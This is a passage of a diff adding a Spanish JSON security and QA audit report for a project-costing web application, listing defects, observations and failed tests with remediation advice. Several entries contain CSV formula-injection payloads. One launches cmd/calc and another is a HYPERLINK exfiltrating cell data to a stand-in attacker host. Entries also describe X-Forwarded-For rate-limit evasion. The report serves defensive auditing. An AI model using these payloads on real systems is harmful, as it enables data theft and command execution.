+      "codigo": "D-AD10b",
+      "modulo": "Adversarial",
+      "titulo": "La importación crea servicios \"por recursos\" con costo fijo y moneda arbitrarios, sin recursos",
+      "descripcion": "La regla de alta individual fuerza costo calculado (USD) para servicios POR_RECURSOS, pero la importación acepta el costo y la moneda del archivo.",
+      "pasos": "Importar fila SERVICIO / POR_RECURSOS / costo 999 / PYG",
+      "esperado": "Rechazo o costo 0 USD calculado por recursos",
+      "obtenido": "POR_RECURSOS | 999.000000 | PYG | 0",
+      "severidad": "BAJO",
+      "prioridad": "Baja",
+      "impacto": "Datos de catálogo incoherentes (costo de referencia que no proviene de recursos).",
+      "recomendacion": "Aplicar en la importación las mismas reglas que en el alta (reutilizar ComponentesService.crear).",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-028",
+      "casos": "AD10"
+    },
+    {
+      "codigo": "D-AD10c",
+      "modulo": "Adversarial",
+      "titulo": "La importación acepta valores con fórmulas (=, +, -, @) que luego se exportan sin neutralizar",
+      "descripcion": "Complementa D-S10: un archivo importado puede plantar fórmulas en el catálogo.",
+      "pasos": "Importar descripción =cmd|...; exportar CSV",
+      "esperado": "Neutralizar o rechazar",
+      "obtenido": "=cmd|' /C calc'!A0",
+      "severidad": "BAJO",
+      "prioridad": "Media",
+      "impacto": "Vector de entrega para D-S10.",
+      "recomendacion": "Sanitizar en importación y exportación.",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-029",
+      "casos": "AD10"
+    },
+    {
+      "codigo": "D-AD14",
+      "modulo": "Adversarial",
+      "titulo": "Altas simultáneas de proyectos fallan por colisión del código autogenerado",
+      "descripcion": "De 15 altas simultáneas, 9 fallaron: el código PRY-AAAA-NNNN se calcula leyendo el máximo y reintenta solo 3 veces.",
+      "pasos": "15 POST /proyectos en paralelo sin código",
+      "esperado": "Todas creadas con códigos únicos",
+      "obtenido": "409,201,201,201,409,409,409,201,409,409,409,409,201,409,201",
+      "severidad": "BAJO",
+      "prioridad": "Baja",
+      "impacto": "En uso simultáneo intenso, algunos usuarios reciben error y deben reintentar.",
+      "recomendacion": "Generar el código con una secuencia de PostgreSQL (o bloqueo consultivo por año).",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-030",
+      "casos": "AD14"
+    },
+    {
+      "codigo": "D-AD17",
+      "modulo": "Adversarial",
+      "titulo": "No se puede duplicar a otro proyecto una planilla que usa la base \"monto referencial de la venta\" si el destino no tiene venta",
+      "descripcion": "El duplicado copia el costo administrativo con esa base y el recálculo falla; la operación se rechaza completa.",
+      "pasos": "POST /planillas/:id/duplicar {idProyectoDestino: proyecto sin venta}",
+      "esperado": "Duplicar y advertir/convertir la línea afectada",
+      "obtenido": "HTTP 422 {\"statusCode\":422,\"codigo\":\"SIN_MONTO_REFERENCIAL\",\"message\":\"El proyecto no tiene una venta con monto referencial; no se puede usar esa base\"}",
+      "severidad": "BAJO",
+      "prioridad": "Baja",
+      "impacto": "Hay que eliminar la póliza antes de duplicar.",
+      "recomendacion": "Copiar dejando esas líneas en monto manual o informar cuáles se omitieron.",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-031",
+      "casos": "AD17"
+    },
+    {
+      "codigo": "D-V01",
+      "modulo": "Ventas",
+      "titulo": "Editar el monto referencial de una venta exige reenviar la moneda aunque ya esté registrada",
+      "descripcion": "PATCH /ventas/:id con solo montoReferencial responde 422; la validación exige monedaMonto en cada edición parcial.",
+      "pasos": "1) Venta con monto y moneda. 2) PATCH /ventas/:id {montoReferencial:\"...\"}.",
+      "esperado": "200 usando la moneda ya registrada",
+      "obtenido": "HTTP 422 (observado al preparar AD08b; el arnés debió enviar monedaMonto)",
+      "severidad": "BAJO",
+      "prioridad": "Baja",
+      "impacto": "Clientes de la API (integraciones) deben conocer y reenviar datos no modificados.",
+      "recomendacion": "En edición parcial, validar el par monto/moneda contra el valor persistido.",
+      "casos": "AD08b",
+      "suite": "Adversarial (2.ª auditoría)",
+      "suiteId": "adversarial",
+      "id": "DEF-032"
+    }
+  ],
+  "observaciones": [
+    [
+      "OBS-01",
+      "Seguridad",
+      "Cookies sin atributo Secure en el entorno de auditoría (COOKIE_SECURE=false, HTTP local). En producción con HTTPS debe activarse.",
+      "S04",
+      "Configuración de despliegue"
+    ],
+    [
+      "OBS-02",
+      "Seguridad",
+      "No se envían cabeceras Content-Security-Policy ni Strict-Transport-Security.",
+      "S05",
+      "Agregar CSP y HSTS en el proxy o en Next/Nest"
+    ],
+    [
+      "OBS-03",
+      "Base de datos",
+      "Claves foráneas sin índice de soporte (ver BD14 y INFORME_BASE_DE_DATOS.md).",
+      "BD14",
+      "Crear índices en FKs consultadas"
+    ],
+    [
+      "OBS-04",
+      "Rendimiento",
+      "El índice trigram de componentes no es elegido por el planificador con 10.000 componentes (Seq Scan).",
+      "R03",
+      "Reevaluar con volumen real; usar ILIKE con prefijo o pg_trgm con operador %"
+    ],
+    [
+      "OBS-05",
+      "Rendimiento/Seguridad",
+      "Detrás del frontend (o en Docker) todas las solicitudes llegan a la API con la IP del proxy: el límite de 600/min y el de autenticación se comparten entre todos los usuarios.",
+      "AD13",
+      "Ver defecto de AD13; configurar trust proxy por red y propagar la IP real"
+    ],
+    [
+      "OBS-06",
+      "Funcionalidad incompleta",
+      "Cálculo de margen/precio de propuesta no implementado (solo costo). Módulos satélite (relevamiento, propuesta, precios referenciales, especificaciones, licitación) son navegación \"Pronto\" sin funcionalidad.",
+      "X01",
+      "Planificar como alcance pendiente"
+    ],
+    [
+      "OBS-07",
+      "Documentación",
+      "Swagger documenta rutas y cuerpos pero no respuestas ni ejemplos.",
+      "X05",
+      "Completar decoradores @ApiResponse"
+    ],
+    [
+      "OBS-08",
+      "Infraestructura",
+      "Despliegue Docker en Windows 11 no verificado en esta auditoría.",
+      "X07",
+      "Verificación en el equipo del usuario"
+    ]
+  ],
+  "matrizResumen": {
+    "APROBADO": 141,
+    "PENDIENTE DE CORRECCIÓN": 26,
+    "RECHAZADO": 0,
+    "BLOQUEADO": 0,
+    "NO EJECUTADO": 2
+  },
+  "requisitos": 169,
+  "rechazados": [
+    {
+      "id": "D11",
+      "estado": "RECHAZADO",
+      "suite": "Funcional (módulos A–K)",
+      "descripcion": "Un usuario no puede elevar sus propios privilegios",
+      "obtenido": "global 403; permisos 403; ADMIN en proyecto 422; GERENCIA en proyecto 201; anular 201 | FALLA: coordinador se auto-asigna GERENCIA (201) y luego ANULA planillas (201), permiso que su rol no tenía",
+      "defectos": [
+        "DEF-001"
+      ]
+    },
+    {
+      "id": "D13",
+      "estado": "RECHAZADO",
+      "suite": "Funcional (módulos A–K)",
+      "descripcion": "Datos de un proyecto no consultables sin autorización",
+      "obtenido": "directas 403; indirectas: ventas 3, empresa 3, trazabilidad 1, correos 7 | FALLA: fuga de datos de otros proyectos: ventas 3, empresa 3, trazabilidad 1",
+      "defectos": [
+        "DEF-002"
+      ]
+    },
+    {
+      "id": "G07",
+      "estado": "RECHAZADO",
+      "suite": "Funcional (módulos A–K)",
+      "descripcion": "Numeración de ítems (incl. eliminar y reordenar)",
+      "obtenido": "1:001, 2:002, 3:003 | FALLA: código del ítem eliminado reutilizado (1:001,2:002,3:003)",
+      "defectos": [
+        "DEF-019"
+      ]
+    },
+    {
+      "id": "H10b",
+      "estado": "RECHAZADO",
+      "suite": "Funcional (módulos A–K)",
+      "descripcion": "Mismo servicio: costo unitario en catálogo = en planilla (mismo TC)",
+      "obtenido": "catálogo 343.877552 / planilla 343.877600 | FALLA: catálogo 343.877552 vs planilla 343.877600",
+      "defectos": [
+        "DEF-020"
+      ]
+    },
+    {
+      "id": "H12",
+      "estado": "RECHAZADO",
+      "suite": "Funcional (módulos A–K)",
+      "descripcion": "Costo de servicio del catálogo tras registrar un nuevo tipo de cambio",
+      "obtenido": "catálogo 343.877552 / desglose 338.000000 | FALLA: catálogo 343.877552 vs desglose con TC vigente 338.000000",
+      "defectos": [
+        "DEF-008"
+      ]
+    },
+    {
+      "id": "S06",
+      "estado": "RECHAZADO",
+      "suite": "Cálculos, BD y seguridad",
+      "descripcion": "Documentación Swagger expuesta en producción",
+      "obtenido": "HTTP 200 | FALLA: GET /api/docs → 200 sin autenticación",
+      "defectos": [
+        "DEF-022"
+      ]
+    },
+    {
+      "id": "S10",
+      "estado": "RECHAZADO",
+      "suite": "Cálculos, BD y seguridad",
+      "descripcion": "Inyección de fórmulas en exportación CSV del catálogo",
+      "obtenido": "CSV-INJ,\"=HYPERLINK(\"\"http://atacante.test/?d=\"\"&A1,\"\"Ver\"\")\",BIEN,,0,USD,u,,,,,ACTIVO | FALLA: línea exportada: CSV-INJ,\"=HYPERLINK(\"\"http://atacante.test/?d=\"\"&A1,\"\"Ver\"\")\",BIEN,,0,USD,u,,,,,ACTIVO",
+      "defectos": [
+        "DEF-009"
+      ]
+    },
+    {
+      "id": "S11",
+      "estado": "RECHAZADO",
+      "suite": "Cálculos, BD y seguridad",
+      "descripcion": "Enumeración de cuentas por mensaje de bloqueo",
+      "obtenido": "CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CUENTA_BLOQUEADA | CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS | FALLA: existente: CUENTA_BLOQUEADA / inexistente: CREDENCIALES_INVALIDAS",
+      "defectos": [
+        "DEF-023"
+      ]
+    },
+    {
+      "id": "E2E-1",
+      "estado": "RECHAZADO",
+      "suite": "UI/UX y E2E",
+      "descripcion": "Flujo 1: empresa → proyecto → venta privada → asignar asesor y preventa → cerrar sesión → reingresar → persistencia",
+      "obtenido": "proyecto 1044; ventas en BD 14; BD Flujo Uno SA | Venta privada flujo uno | 2 | FALLA: venta creada desde el formulario quedó seleccionada (Sin venta asociada)",
+      "defectos": [
+        "DEF-011"
+      ]
+    },
+    {
+      "id": "UI-I17",
+      "estado": "RECHAZADO",
+      "suite": "UI/UX y E2E",
+      "descripcion": "Vista previa \"Costo total resultante\" del diálogo vs total guardado por el backend (costos encadenados)",
+      "obtenido": "vista previa 3502.01; guardado 3600.9600 | FALLA: vista previa 3502.01 vs total guardado 3600.9600",
+      "defectos": [
+        "DEF-010"
+      ]
+    },
+    {
+      "id": "UI-TZ",
+      "estado": "RECHAZADO",
+      "suite": "UI/UX y E2E",
+      "descripcion": "Fechas mostradas a un usuario en Paraguay (America/Asuncion)",
+      "obtenido": "mostrado \"09 feb. 2027\" | FALLA: fecha de cierre cargada 2027-02-10; mostrada \"09 feb. 2027\"",
+      "defectos": [
+        "DEF-003"
+      ]
+    },
+    {
+      "id": "UI-VENTAS",
+      "estado": "RECHAZADO",
+      "suite": "UI/UX y E2E",
+      "descripcion": "Con más de 200 ventas, el selector del formulario de proyecto ofrece todas",
+      "obtenido": "200 opciones de 210 | FALLA: 200 opciones de 210 ventas; \"LPN 77/2026 Flujo dos\" disponible: false",
+      "defectos": [
+        "DEF-004"
+      ]
+    },
+    {
+      "id": "UI-CONFIRM",
+      "estado": "RECHAZADO",
+      "suite": "UI/UX y E2E",
+      "descripcion": "Acciones destructivas piden confirmación (desactivar empresa/componente/usuario, eliminar ítem, anular)",
+      "obtenido": "empresa sin confirmación (INACTIVO); eliminar ítem con confirmación | FALLA: empresa: confirmación 0 (quedó INACTIVO); ítem: confirmación 1",
+      "defectos": [
+        "DEF-024"
+      ]
+    },
+    {
+      "id": "X04",
+      "estado": "RECHAZADO",
+      "suite": "Requisitos transversales",
+      "descripcion": "Suites automatizadas del proyecto (unitarias e integración)",
+      "obtenido": "motor de cálculo: 11 pruebas; integración: 1 failed, 54 passed, 55 total; fallida: 6. Trazabilidad, dashboard y auditoría › el motor de trazabilidad muestra el uso del FortiGate en planillas, distribuidor y acompañantes | FALLA: 11 vitest; jest 1 failed, 54 passed, 55 total; fallidas: 6. Trazabilidad, dashboard y auditoría › el motor de trazabilidad muestra el uso del FortiGate en planillas, distribuidor y acompañantes",
+      "defectos": [
+        "DEF-025"
+      ]
+    },
+    {
+      "id": "X07",
+      "estado": "NO EJECUTADO",
+      "suite": "Requisitos transversales",
+      "descripcion": "Despliegue Docker en Windows 11 del usuario",
+      "obtenido": "No se dispone de un equipo Windows 11 en el entorno de auditoría. (Docker se probó en Linux con adaptación de red para el proxy del entorno; ver nota X06).",
+      "defectos": []
+    },
+    {
+      "id": "AD01",
+      "estado": "RECHAZADO",
+      "suite": "Adversarial (2.ª auditoría)",
+      "descripcion": "Dos usuarios modifican simultáneamente la misma línea de una planilla",
+      "obtenido": "200/200; final 5.0000; cabecera con revisión vieja 409 | FALLA: ambas respuestas 200/200; valor final 5.0000; ninguna detectó el conflicto",
+      "defectos": [
+        "DEF-012"
+      ]
+    },
+    {
+      "id": "AD04",
+      "estado": "RECHAZADO",
+      "suite": "Adversarial (2.ª auditoría)",
+      "descripcion": "Conexión interrumpida durante el guardado y reintento del usuario",
+      "obtenido": "filas tras corte 1; tras reintento 2 | FALLA: cliente: AbortError; filas tras corte 1; tras reintento 2",
+      "defectos": [
+        "DEF-013"
+      ]
+    },
+    {
+      "id": "AD05",
+      "estado": "RECHAZADO",
+      "suite": "Adversarial (2.ª auditoría)",
+      "descripcion": "Doble envío simultáneo de altas (ítem, componente, planilla)",
+      "obtenido": "ítems duplicados: 2; componentes: 2; planillas: 2; códigos de serie únicos: t | FALLA: ítems 2, componentes 2, planillas 2 (códigos únicos t)",
+      "defectos": [
+        "DEF-013"
+      ]
+    },
+    {
+      "id": "AD06",
+      "estado": "RECHAZADO",
+      "suite": "Adversarial (2.ª auditoría)",
+      "descripcion": "Desactivar componentes y distribuidores usados históricamente",
+      "obtenido": "histórico intacto true; distribuidor inactivo → 201; actualizar costos con inactivo → 201 | FALLA: precio de distribuidor INACTIVO usado en nueva planilla → 201; \"actualizar costos\" con componente inactivo → 201 sin aviso (línea omitida en silencio)",
+      "defectos": [
+        "DEF-014",
+        "DEF-026"
+      ]
+    },
+    {
+      "id": "AD08b",
+      "estado": "RECHAZADO",
+      "suite": "Adversarial (2.ª auditoría)",
+      "descripcion": "Cambiar el monto referencial de la venta usada como base de una póliza",
+      "obtenido": "aprobada 2000.0000; borrador 2000; nueva versión 500; reintento 500; planillas 2 | FALLA: borrador muestra gestiones 2000 calculadas con el monto anterior (debería 4000 o advertir); nueva versión tras cambiar la venta → 500 \"Error interno del servidor\"",
+      "defectos": [
+        "DEF-005",
+        "DEF-006"
+      ]
+    },
+    {
+      "id": "AD10",
+      "estado": "RECHAZADO",
+      "suite": "Adversarial (2.ª auditoría)",
+      "descripcion": "Archivos de importación corruptos o maliciosos",
+      "obtenido": "xlsx corrupto: 500; archivo vacío: 422; solo cabecera: 201; extensión no permitida: 422; sin columnas obligatorias: 422; 5001 filas: 422; punto y coma con comas en descripción: 422; tipo cambia de BIEN a SERVICIO: 422; inyección de fórmula: 201; servicio POR_RECURSOS con costo y moneda PYG: 201 | FALLA: 500 en: xlsx corrupto (Error interno del servidor); servicio POR_RECURSOS importado con costo fijo POR_RECURSOS|999.000000|PYG|0; fórmula aceptada en importación: =cmd|' /C calc'!A0",
+      "defectos": [
+        "DEF-027",
+        "DEF-028",
+        "DEF-029"
+      ]
+    },
+    {
+      "id": "AD12",
+      "estado": "RECHAZADO",
+      "suite": "Adversarial (2.ª auditoría)",
+      "descripcion": "Dos pestañas renuevan la sesión al mismo tiempo (refresh token rotativo)",
+      "obtenido": "simultánea 200/200; siguiente 401/401; me 401/401; sesión REUTILIZACION_REFRESH | FALLA: renovación simultánea 200/200; siguiente renovación 401/401; me 401/401; sesión: REUTILIZACION_REFRESH",
+      "defectos": [
+        "DEF-015"
+      ]
+    },
+    {
+      "id": "AD13",
+      "estado": "RECHAZADO",
+      "suite": "Adversarial (2.ª auditoría)",
+      "descripcion": "Evadir el límite por IP falsificando X-Forwarded-For a través del frontend (Next)",
+      "obtenido": "cliente externo http://192.0.2.2:3000: control 401,401,401,401,401,401,401,401,401,401,429,429 (IP 127.0.0.1); falsificado 401,401,401,401,401,401,401,401,401,401,401,401,401,401 (IP registrada 203.0.113.14) | FALLA: control sin falsificar 401,401,401,401,401,401,401,401,401,401,429,429 (IP 127.0.0.1); con X-Forwarded-For falso 401,401,401,401,401,401,401,401,401,401,401,401,401,401; IP registrada 203.0.113.14",
+      "defectos": [
+        "DEF-007"
+      ]
+    },
+    {
+      "id": "AD14",
+      "estado": "RECHAZADO",
+      "suite": "Adversarial (2.ª auditoría)",
+      "descripcion": "Creación simultánea de 15 proyectos y de 5 componentes con el mismo código",
+      "obtenido": "proyectos: 409,201,201,201,409,409,409,201,409,409,409,409,201,409,201; componentes mismo código: 409,201,409,409,409 | FALLA: proyectos 409,201,201,201,409,409,409,201,409,409,409,409,201,409,201",
+      "defectos": [
+        "DEF-030"
+      ]
+    },
+    {
+      "id": "AD15",
+      "estado": "RECHAZADO",
+      "suite": "Adversarial (2.ª auditoría)",
+      "descripcion": "Restaurar el costo de catálogo de una línea con distribuidor no preferido y costo modificado",
+      "obtenido": "distribuidor 1, costo 400.000000 | FALLA: tras restaurar: distribuidor 1 costo 400.000000 (esperado 2 / 450)",
+      "defectos": [
+        "DEF-016"
+      ]
+    },
+    {
+      "id": "AD16",
+      "estado": "RECHAZADO",
+      "suite": "Adversarial (2.ª auditoría)",
+      "descripcion": "Usar un precio de distribuidor con validez vencida",
+      "obtenido": "HTTP 201 | FALLA: cotización vencida el 2025-03-31 aplicada (201)",
+      "defectos": [
+        "DEF-017"
+      ]
+    },
+    {
+      "id": "AD17",
+      "estado": "RECHAZADO",
+      "suite": "Adversarial (2.ª auditoría)",
+      "descripcion": "Duplicar una planilla con póliza sobre monto referencial a un proyecto sin venta",
+      "obtenido": "HTTP 422 {\"statusCode\":422,\"codigo\":\"SIN_MONTO_REFERENCIAL\",\"message\":\"El proyecto no tiene una venta con monto referencial; no se puede usar esa base\"} | FALLA: HTTP 422 {\"statusCode\":422,\"codigo\":\"SIN_MONTO_REFERENCIAL\",\"message\":\"El proyecto no tiene una venta con monto referencial; no se puede usar esa base\"}",
+      "defectos": [
+        "DEF-031"
+      ]
+    }
+  ]
+}
